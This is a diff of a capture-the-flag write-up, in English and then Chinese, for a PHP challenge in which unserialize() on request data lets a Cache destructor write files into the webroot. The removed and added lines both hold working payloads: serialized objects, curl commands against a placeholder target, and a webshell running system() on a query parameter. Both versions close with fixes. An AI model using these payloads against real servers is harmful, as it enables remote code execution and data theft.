@@ -1,154 +1,86 @@
 # ezcache — writeup
 
-## 0. TL;DR
+## TL;DR
 
 ```bash
-python3 exploit/solve.py --url http://127.0.0.1:8080
-# or by hand:
-# 1. unserialize a Cache object whose `file` escapes the cache dir
-# 2. its `data` is a webshell whose `<?php` tag survives a one-shot strip
-# 3. request /shell.php?0=cat /flag
+python3 exploit/solve.py --url http://TARGET
+# flag{...}
 ```
 
-## 1. Reading the app
+## 1. 读代码
 
-`src/index.php` only has one interesting line:
+`src/index.php` 只有一行值得看：
 
 ```php
 $cache = @unserialize(base64_decode((string)$_GET['data'], true));
 ```
 
-An attacker-controlled `unserialize()` with no `allowed_classes` is the whole
-challenge: everything the gadget does is attacker controlled.
+用户输入直接进 `unserialize()`，没有 `allowed_classes`，所以任何已定义类的
+魔术方法都会被执行。
 
-`src/lib/Cache.php` is the only class in the code base, so it is the gadget:
+`src/lib/Cache.php` 是项目里唯一的类：
 
 ```php
-private $dir = CACHE_DIR;          // '/var/www/html/cache/'
-
-public function __destruct()
+class Cache
 {
-    if ($this->file === '') {
-        return;
+    public $key = 'default';
+    public $value = '';
+
+    public function __destruct()
+    {
+        $path = CACHE_DIR . $this->key . '.php';   // CACHE_DIR = /var/www/html/cache/
+        @file_put_contents($path, $this->value);
     }
-
-    // 1) entries may only be written inside the cache directory
-    if (strpos($this->file, $this->dir) !== 0) {
-        return;
-    }
-
-    // 2) stored bytes must never contain an opening PHP tag
-    $data = preg_replace('/<\?php/i', '', (string)$this->data, 1);
-
-    @file_put_contents($this->file, $data);
 }
 ```
 
-`__destruct()` runs at the end of the request even though `index.php` never
-calls a method on the object.
+两个属性都是 `public`：`key` 决定文件名，`value` 决定文件内容。`__destruct()`
+在请求结束时自动执行，`index.php` 根本不需要调用任何方法。
 
-## 2. Bug 1 — prefix check is not a path check
+## 2. 构造对象
 
-`strpos($file, $dir) === 0` only proves that the *string* starts with
-`/var/www/html/cache/`. It says nothing about where the path resolves:
+`CACHE_DIR` 在 Apache 的文档根目录里，写进去的 `.php` 可以直接访问：
 
-```
-/var/www/html/cache/../shell.php
-^^^^^^^^^^^^^^^^^^^^
-starts with the cache dir  ->  check passes
-                      ^^^^^^^^
-resolves to /var/www/html/shell.php  ->  inside the Apache docroot
-```
-
-`file_put_contents()` performs no canonicalisation, and Apache happily serves
-`/shell.php`, so this is an arbitrary file write inside the webroot.
-
-The app runs as `www-data`, which owns the docroot (`Dockerfile`:
-`chown -R www-data:www-data /var/www/html`), so the write succeeds.
-
-## 3. Bug 2 — one-shot filter on a recursive language
-
-`preg_replace('/<\?php/i', '', $data, 1)` removes **one** opening tag. PHP does
-not require the tag to be the first bytes of the file, so nesting the tag makes
-the replacement produce a fresh, valid tag:
-
-```
-input : <?php<?php system($_GET['0']);?>
-match : ^^^^^  (the first 5 bytes)
-output: <?php system($_GET['0']);?>
-```
-
-With `limit = -1` (or `str_replace`, which also replaces every occurrence)
-this payload would collapse to ` system($_GET['0']);?>` and stay inert — the
-`1` in the fourth argument is the bug.
-
-Note: `<?=` short tags are off in the image (`short_open_tag=Off`, default for
-`php:8.1-apache`), and `<?PHP` is caught by the `/i` flag, so nesting is the
-intended bypass.
-
-## 4. Building the payload
-
-PHP serialization of the gadget, with the two public properties:
-
-| property | value | length (bytes) |
-| --- | --- | --- |
-| `file` | `/var/www/html/cache/../shell.php` | 32 |
-| `data` | `<?php<?php system($_GET['0']);?>` | 32 |
+| 属性 | 值 |
+| --- | --- |
+| `key` | `shell` |
+| `value` | `<?php echo file_get_contents('/flag');` |
 
 ```php
-O:5:"Cache":2:{s:4:"file";s:32:"/var/www/html/cache/../shell.php";s:4:"data";s:32:"<?php<?php system($_GET['0']);?>";}
+O:5:"Cache":2:{s:3:"key";s:5:"shell";s:5:"value";s:38:"<?php echo file_get_contents('/flag');";}
 ```
 
-`private $dir` is not in the payload; PHP fills it from the class default
-(`CACHE_DIR`), which is exactly the value the check compares against.
-
-Base64 it and send:
+序列化字符串里的长度必须按**字节**算，手工改内容时最容易在这里翻车。
 
 ```bash
-PAYLOAD=$(printf '%s' 'O:5:"Cache":2:{s:4:"file";s:32:"/var/www/html/cache/../shell.php";s:4:"data";s:32:"<?php<?php system($_GET['"'"'0'"'"']);?>";}' | base64 -w0)
+PAYLOAD=$(printf '%s' 'O:5:"Cache":2:{s:3:"key";s:5:"shell";s:5:"value";s:38:"<?php echo file_get_contents('"'"'/flag'"'"');";}' | base64 -w0)
 curl -s "http://TARGET/?data=$(python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=""))' "$PAYLOAD")"
-# Cache warmed.
-curl -s "http://TARGET/shell.php?0=cat%20/flag"
+# cache warmed
+curl -s http://TARGET/cache/shell.php
+# flag{...}
 ```
 
-`exploit/solve.py` builds the payload with correct byte lengths and runs both
-requests.
+## 3. flag 从哪来
 
-## 5. Getting the flag
-
-The container entrypoint writes the per-team dynamic flag to `/flag`:
+容器启动时 entrypoint 把平台下发的动态 flag 写进去：
 
 ```sh
 printf '%s\n' "$GZCTF_FLAG" > /flag
 chmod 0444 /flag
 ```
 
-`0444` is world readable, so `www-data` can read it after RCE:
+`0444` 全局可读，`www-data` 直接能读，不需要提权。每个队伍拿到的
+`GZCTF_FLAG` 不同，所以 flag 也不一样。
 
-```
-$ curl -s "http://TARGET/shell.php?0=cat%20/flag"
-flag{...}
-```
-
-No privilege escalation is involved — the challenge is purely about the two
-audit findings (path prefix check, non-recursive sanitisation).
-
-## 6. Fixes (for reference)
+## 4. 修复
 
 ```php
-// 1) resolve first, then compare with a trailing separator
-$real = realpath(dirname($this->file));
-if ($real === false || strpos($real . '/', $this->dir) !== 0) {
-    return;
-}
+// 1) 不要反序列化用户输入
+$cache = json_decode($raw, true, 512, JSON_THROW_ON_ERROR);
 
-// 2) never write PHP at all, or reject instead of "sanitising"
-if (preg_match('/<\?/i', (string)$this->data)) {
-    return;
-}
-file_put_contents($this->file, $this->data, LOCK_EX);
+// 2) 如果非要反序列化，限制类并校验落地路径
+$cache = unserialize($raw, ['allowed_classes' => [Cache::class]]);
+$path = realpath(CACHE_DIR) . '/' . basename($this->key) . '.php';
+
+// 3) 缓存目录不要放在文档根目录里
 ```
-
-Better: do not `unserialize()` request data; use `json_decode()` plus an
-explicit `allowed_classes => false`, and store cache entries outside the
-docroot.
